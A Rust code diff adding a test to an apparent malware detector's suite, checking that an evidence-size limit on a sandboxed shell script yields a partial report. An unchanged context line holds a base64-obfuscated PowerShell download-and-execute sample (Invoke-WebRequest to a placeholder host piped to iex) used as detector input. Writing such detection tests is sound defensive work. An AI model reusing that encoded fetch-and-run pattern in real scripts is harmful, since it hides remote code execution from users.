@@ -2669,6 +2669,30 @@ mod tests {
     }
 
     #[test]
+    fn deleted_file_evidence_budget_produces_a_partial_report() {
+        let detector = Detector::new(AnalysisLimits {
+            max_total_evidence_bytes: 2,
+            ..AnalysisLimits::default()
+        });
+        let (report, runbox) = detector
+            .analyze_with_mode_retaining_runbox(
+                DetectorInput::linux_shell_script(
+                    "printf aa > /tmp/a; rm /tmp/a; echo later > /tmp/later",
+                ),
+                AnalysisMode::Thorough,
+            )
+            .unwrap();
+
+        assert_eq!(report.analysis_status, AnalysisStatus::Partial);
+        let runbox = runbox.unwrap();
+        assert_eq!(
+            runbox.host().deleted_file_content(1).unwrap(),
+            Some(b"aa".to_vec())
+        );
+        assert!(runbox.host().virtual_file("/tmp/later").is_none());
+    }
+
+    #[test]
     fn encoded_network_chain_is_malicious_and_explainable() {
         let script = "$x='SW52b2tlLVdlYlJlcXVlc3QgJ2h0dHBzOi8vZXhhbXBsZS5pbnZhbGlkL3BheWxvYWQn'; iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($x)))";
         let report = Detector::default()
